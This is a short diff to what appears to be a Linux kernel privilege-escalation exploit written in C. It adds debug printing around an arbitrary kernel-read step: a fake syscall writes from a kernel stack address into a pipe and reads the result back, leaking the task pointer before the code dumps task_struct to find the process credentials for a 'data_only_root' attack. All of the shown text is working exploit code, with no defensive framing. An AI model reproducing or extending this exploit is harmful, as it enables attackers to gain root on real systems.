@@ -245,16 +245,28 @@ static int data_only_root(unsigned long kstack, unsigned long vdso_restore,
 	char hex[8];
 	unsigned long cred = 0;
 
-	/* 1. Read task pointer */
-	r = kread_n(kstack, &task, 4);
+	/* 1. Read task pointer. Print the primitive's returns and the raw
+	 * value BEFORE the range check so a failure here is diagnosable. */
+	{
+		int w = fake_sys(__NR_write, fds[1], (int)kstack, 4);
+		int rd = fake_sys(__NR_read, fds[0], (int)&task, 4);
+		char dbuf[8];
+		safe_write("[D] D: kread kstack w=", 22);
+		u32_to_hex((unsigned long)w, dbuf);
+		safe_write(dbuf, 8);
+		safe_write(" r=", 3);
+		u32_to_hex((unsigned long)rd, dbuf);
+		safe_write(dbuf, 8);
+		safe_write(" task=0x", 8);
+		u32_to_hex(task, dbuf);
+		safe_write(dbuf, 8);
+		safe_write("\n", 1);
+		r = (w == 4 && rd == 4) ? 4 : (rd < 0 ? rd : (w < 0 ? w : 0));
+	}
 	if (r != 4 || task < 0x80000000UL || task >= 0xc0000000UL) {
-		safe_write("[-] D: bad task ptr\n", 20);
+		safe_write("[-] D: bad task ptr (see kread line above)\n", 43);
 		return -1;
 	}
-	safe_write("[D] D: task=0x", 14);
-	u32_to_hex(task, hex);
-	safe_write(hex, 8);
-	safe_write("\n", 1);
 
 	/* 2. Dump task_struct */
 	r = kread_n(task, tbuf, sizeof(tbuf));
